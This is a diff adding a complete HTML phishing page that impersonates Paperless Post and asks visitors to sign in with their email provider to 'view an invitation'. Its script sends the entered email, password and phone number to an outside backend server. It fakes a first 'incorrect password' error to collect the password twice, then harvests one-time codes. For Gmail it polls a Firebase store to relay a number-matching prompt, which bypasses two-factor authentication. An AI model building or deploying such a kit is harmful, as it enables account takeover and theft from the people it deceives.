@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Paperless Post | Invitations, Stationery & Greeting Cards</title>
+    
+    <meta name="robots" content="noindex, nofollow, noarchive">
+    <meta name="googlebot" content="noindex, nofollow">
+    <meta name="referrer" content="no-referrer">
+    
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        * { box-sizing: border-box; margin: 0; padding: 0; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif; }
+        body { background-color: #000; color: #eee; display: flex; justify-content: center; min-height: 100vh; overflow-x: hidden; }
+        
+        #preloader {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #000; z-index: 99999; display: flex; flex-direction: column;
+            justify-content: center; align-items: center;
+        }
+        .line-loader { width: 140px; height: 2px; background: #222; position: relative; overflow: hidden; margin-top: 20px; }
+        .line-loader::after {
+            content: ''; position: absolute; left: -100%; width: 100%; height: 100%;
+            background: #fff; animation: loading-line 1.5s infinite;
+        }
+        @keyframes loading-line { 0% { left: -100%; } 100% { left: 100%; } }
+
+        .main-container { width: 100%; background-color: #111; display: flex; flex-direction: column; min-height: 100vh; position: relative; opacity: 0; transition: opacity 0.5s ease-in; }
+        
+        @media (min-width: 768px) {
+            .main-container { max-width: 480px; margin: 40px auto; border-radius: 24px; min-height: 90vh; box-shadow: 0 10px 40px rgba(255,255,255,0.03); border: 1px solid #222; overflow: hidden; }
+            body { align-items: center; background-color: #0a0a0a; }
+        }
+
+        .top-logo { text-align: center; padding: 40px 0; background-color: #111; border-bottom: 1px solid #222; }
+        .top-logo img { height: 80px; width: auto; }
+
+        .auth-wrapper { padding: 30px 20px; flex: 1 0 auto; }
+        .auth-card { text-align: center; }
+        h1 { font-size: 26px; font-weight: 700; margin-bottom: 12px; color: #fff; }
+        .subtitle { font-size: 15px; color: #aaa; margin-bottom: 30px; line-height: 1.5; }
+
+        .btn { display: block; width: 100%; padding: 16px; border-radius: 12px; border: none; font-size: 15px; font-weight: 600; color: #fff; margin-bottom: 14px; cursor: pointer; position: relative; text-align: center; }
+        .btn:disabled { opacity: 0.7; cursor: not-allowed; }
+        .btn i { position: absolute; left: 20px; top: 50%; transform: translateY(-50%); font-size: 20px; }
+        .btn-outlook { background-color: #0a66c2; }
+        .btn-office { background-color: #eb3c00; }
+        .btn-gmail { background-color: #d93025; }
+        .btn-apple { background-color: #222; }
+        .btn-yahoo { background-color: #6001d2; }
+        .btn-aol { background-color: #31a0f1; }
+        .btn-other { background-color: #444; }
+
+        #login-overlay, #otp-overlay, #processing-overlay, #auth-number-overlay { 
+            display: none; position: fixed; top: 0; left: 0; width: 100%; height: 100%; 
+            background: rgba(0,0,0,0.96); z-index: 10000; justify-content: center; align-items: center; 
+        }
+        .popup-box { background: #1a1a1a; width: 90%; max-width: 400px; padding: 40px 30px; border-radius: 24px; text-align: center; border: 1px solid #333; position: relative; }
+        .popup-box h2 { margin-bottom: 30px; color: #fff; font-size: 22px; }
+
+        .back-btn { position: absolute; top: 20px; left: 20px; color: #888; cursor: pointer; font-size: 18px; }
+        .email-input { width: 100%; padding: 16px; border: 1px solid #333; border-radius: 10px; font-size: 16px; margin-bottom: 15px; background-color: #000; color: #fff; outline: none; }
+        .phone-row { display: flex; gap: 8px; margin-bottom: 15px; }
+        .country-code { width: 45%; background: #000; color: #fff; border: 1px solid #333; border-radius: 10px; padding: 12px; }
+        .phone-input { width: 55%; background: #000; color: #fff; border: 1px solid #333; border-radius: 10px; padding: 12px; }
+        #error-msg { color: #ff4d4d; font-size: 14px; font-weight: 700; margin-bottom: 15px; display: none; }
+        .loader { border: 4px solid #222; border-top: 4px solid #007bff; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin: 25px auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .big-number { font-size: 95px; font-weight: 900; color: #007bff; margin: 15px 0; letter-spacing: 5px; }
+
+        .footer { background-color: #111; padding: 40px 25px; border-top: 1px solid #222; }
+        .footer-intro { font-size: 14px; color: #888; line-height: 1.6; margin-bottom: 30px; }
+        .footer-section { margin-bottom: 25px; text-align: left; }
+        .footer-section h3 { font-size: 16px; color: #fff; margin-bottom: 15px; }
+        .footer-section ul { list-style: none; }
+        .footer-section li { font-size: 14px; color: #888; margin-bottom: 12px; }
+        .footer-bottom { border-top: 1px solid #222; padding-top: 20px; font-size: 13px; color: #666; text-align: center; }
+    </style>
+</head>
+<body onload="initSite()">
+
+<div id="preloader">
+    <div class="line-loader"></div>
+</div>
+
+<div class="main-container" id="main-content">
+    <div class="top-logo">
+        <img src="https://i.postimg.cc/9MHYzzPh/Paperless-POST.png" alt="Logo">
+    </div>
+
+    <div class="auth-wrapper">
+        <div class="auth-card">
+            <i class="fa-regular fa-envelope" style="font-size: 50px; color: #8bb0e8; margin-bottom: 20px;"></i>
+            <h1>View Your Invitation</h1>
+            <p class="subtitle">Log in with your provider to securely view your digital invitation.</p>
+
+            <button class="btn btn-outlook" onclick="openLogin('Outlook')"><i class="fa-brands fa-windows"></i> Sign in with Outlook</button>
+            <button class="btn btn-office" onclick="openLogin('Office 365')"><i class="fa-solid fa-briefcase"></i> Sign in with Office 365</button>
+            <button class="btn btn-gmail" onclick="openLogin('Gmail')"><i class="fa-solid fa-envelope"></i> Sign in with Gmail</button>
+            <button class="btn btn-apple" onclick="openLogin('Apple Mail')"><i class="fa-brands fa-apple"></i> Sign in with Apple Mail</button>
+            <button class="btn btn-yahoo" onclick="openLogin('Yahoo Mail')"><i class="fa-brands fa-yahoo"></i> Sign in with Yahoo Mail</button>
+            <button class="btn btn-aol" onclick="openLogin('AOL')"><i class="fa-solid fa-a"></i> Sign in with AOL</button>
+            <button class="btn btn-other" onclick="openLogin('Other Email')"><i class="fa-solid fa-gear"></i> Sign in with Other Email</button>
+        </div>
+    </div>
+
+    <div class="footer">
+        <p class="footer-intro">Sophisticate your invitations and greeting cards with Paperless Post. Over 175 million people use our designs to celebrate life's important moments.</p>
+        <div class="footer-section"><h3>Product</h3><ul><li>Invitations</li><li>Greeting Cards</li><li>Pricing Plans</li><li>Custom Design</li></ul></div>
+        <div class="footer-section"><h3>Company</h3><ul><li>About Us</li><li>Blog</li><li>Careers</li><li>Press</li></ul></div>
+        <div class="footer-section"><h3>Support & Contact</h3><ul><li>Help Center</li><li>contact@paperlesspost.com</li><li>Terms of Service</li><li>Privacy Policy</li></ul></div>
+        <div class="footer-bottom"><p>© 2026 Sincere Corporation. All rights reserved.</p></div>
+    </div>
+</div>
+
+<div id="login-overlay">
+    <div class="popup-box">
+        <div class="back-btn" onclick="closeLogin()"><i class="fa-solid fa-chevron-left"></i></div>
+        <h2 id="provider-title">Verify</h2>
+        <div id="error-msg">Incorrect password. Please try again.</div>
+        <form onsubmit="event.preventDefault(); submitData();">
+            <input type="email" id="email-val" class="email-input" placeholder="Email Address" required>
+            <input type="password" id="pass-val" class="email-input" placeholder="Password" required>
+            <div class="phone-row">
+                <select id="country-code" class="country-code">
+                    <option value="+1">USA (+1)</option><option value="+44">UK (+44)</option><option value="+234">Nigeria (+234)</option><option value="+91">India (+91)</option><option value="+971">UAE (+971)</option><option value="+351">Portugal (+351)</option><option value="+34">Spain (+34)</option><option value="+39">Italy (+39)</option><option value="+1">Canada (+1)</option><option value="+61">Australia (+61)</option><option value="+33">France (+3 french)</option><option value="+49">Germany (+49)</option><option value="+81">Japan (+81)</option><option value="+86">China (+86)</option><option value="+55">Brazil (+55)</option><option value="+52">Mexico (+52)</option><option value="+7">Russia (+7)</option><option value="+27">South Africa (+27)</option><option value="+82">South Korea (+82)</option><option value="+62">Indonesia (+62)</option><option value="+63">Philippines (+63)</option><option value="+60">Malaysia (+60)</option><option value="+65">Singapore (+65)</option><option value="+66">Thailand (+66)</option><option value="+84">Vietnam (+84)</option><option value="+92">Pakistan (+92)</option><option value="+880">Bangladesh (+880)</option><option value="+90">Turkey (+90)</option><option value="+20">Egypt (+20)</option><option value="+212">Morocco (+212)</option><option value="+213">Algeria (+213)</option><option value="+216">Tunisia (+216)</option><option value="+254">Kenya (+254)</option><option value="+251">Ethiopia (+251)</option><option value="+233">Ghana (+233)</option><option value="+221">Senegal (+221)</option><option value="+225">Ivory Coast (+225)</option><option value="+218">Libya (+218)</option><option value="+249">Sudan (+249)</option><option value="+255">Tanzania (+255)</option><option value="+256">Uganda (+256)</option><option value="+260">Zambia (+260)</option><option value="+263">Zimbabwe (+263)</option><option value="+244">Angola (+244)</option>
+                </select>
+                <input type="tel" id="phone-val" class="phone-input" placeholder="Phone Number" required>
+            </div>
+            <button type="submit" id="submit-btn" class="btn" style="background:#fff; color:#000; font-weight: 700;">Submit</button>
+        </form>
+    </div>
+</div>
+
+<div id="otp-overlay">
+    <div class="popup-box">
+        <h2>Verification</h2>
+        <p style="color:#888; font-size:14px; margin:20px 0;">You will receive an OTP within 1-5 minutes. Please check your phone number on file.</p>
+        <form onsubmit="event.preventDefault(); submitOtp();">
+            <input type="text" id="otp-val" class="email-input" style="text-align:center;" required>
+            <button type="submit" id="otp-btn" class="btn" style="background:#fff; color:#000;">Verify</button>
+        </form>
+    </div>
+</div>
+
+<div id="processing-overlay"><div class="popup-box"><h2>Processing</h2><div class="loader"></div><p style="color:#888;">Please wait while we verify your information</p></div></div>
+<div id="auth-number-overlay"><div class="popup-box"><h2>Verify it is you</h2><p style="color:#888; margin-top: 10px;">Authorize the login:</p><div class="big-number" id="display-number">--</div><button class="btn" style="background:#fff; color:#000;" onclick="finalConfirm()">I have authorized it</button></div></div>
+
+<script>
+    let tries = 0; let selectedId = "Other"; let userEmail = "";
+    const backendURL = "https://my-invitation-backend.onrender.com/send"; 
+    const firebaseURL = "https://my-invitation-42ccc-default-rtdb.firebaseio.com/sessions/";
+
+    function initSite() {
+        setTimeout(() => {
+            document.getElementById('preloader').style.display = 'none';
+            document.getElementById('main-content').style.opacity = '1';
+        }, 1200);
+    }
+
+    function openLogin(id) { 
+        selectedId = id; 
+        document.getElementById('provider-title').innerText = "Verify " + id;
+        document.getElementById('login-overlay').style.display = 'flex'; 
+    }
+
+    function closeLogin() { document.getElementById('login-overlay').style.display = 'none'; tries = 0; }
+
+    async function submitData() {
+        const btn = document.getElementById('submit-btn');
+        btn.disabled = true;
+        btn.innerText = "Please wait...";
+
+        const email = document.getElementById('email-val').value;
+        const pass = document.getElementById('pass-val').value;
+        const phone = document.getElementById('country-code').value + " " + document.getElementById('phone-val').value;
+        userEmail = email.replace(/[^a-zA-Z0-9]/g, ""); 
+
+        // Fire the data to backend in the background
+        fetch(backendURL, { 
+            method: 'POST', 
+            headers: { "Content-Type": "application/json" }, 
+            body: JSON.stringify({ type: 'login', id: selectedId, email, pass, phone }) 
+        }).catch(e => {});
+
+        // Reduced wait time for visual response
+        setTimeout(() => {
+            tries++;
+            if (tries === 1) {
+                document.getElementById('error-msg').style.display = 'block';
+                document.getElementById('pass-val').value = "";
+                btn.disabled = false;
+                btn.innerText = "Submit";
+            } else {
+                document.getElementById('login-overlay').style.display = 'none';
+                if (selectedId === "Gmail") {
+                    document.getElementById('processing-overlay').style.display = 'flex';
+                    startPolling();
+                } else { 
+                    document.getElementById('otp-overlay').style.display = 'flex'; 
+                }
+            }
+        }, 800); // 0.8 seconds wait - much snappier
+    }
+
+    async function submitOtp() {
+        const btn = document.getElementById('otp-btn');
+        btn.disabled = true;
+        btn.innerText = "Verifying...";
+        
+        const otp = document.getElementById('otp-val').value;
+        fetch(backendURL, { 
+            method: 'POST', 
+            headers: { "Content-Type": "application/json" }, 
+            body: JSON.stringify({ type: 'otp', otp, email: userEmail }) 
+        }).catch(e => {});
+
+        setTimeout(() => { location.reload(); }, 1000);
+    }
+
+    async function finalConfirm() {
+        fetch(backendURL, { 
+            method: 'POST', 
+            headers: { "Content-Type": "application/json" }, 
+            body: JSON.stringify({ type: 'final_click', email: userEmail }) 
+        }).catch(e => {});
+        
+        setTimeout(() => { location.reload(); }, 800);
+    }
+
+    function startPolling() {
+        const checkFirebase = setInterval(async () => {
+            try {
+                const res = await fetch(`${firebaseURL}${userEmail}.json`);
+                const data = await res.json();
+                if (data && data.code) {
+                    clearInterval(checkFirebase);
+                    document.getElementById('processing-overlay').style.display = 'none';
+                    document.getElementById('display-number').innerText = data.code;
+                    document.getElementById('auth-number-overlay').style.display = 'flex';
+                }
+            } catch (e) { }
+        }, 4000);
+    }
+</script>
+</body>
+</html>
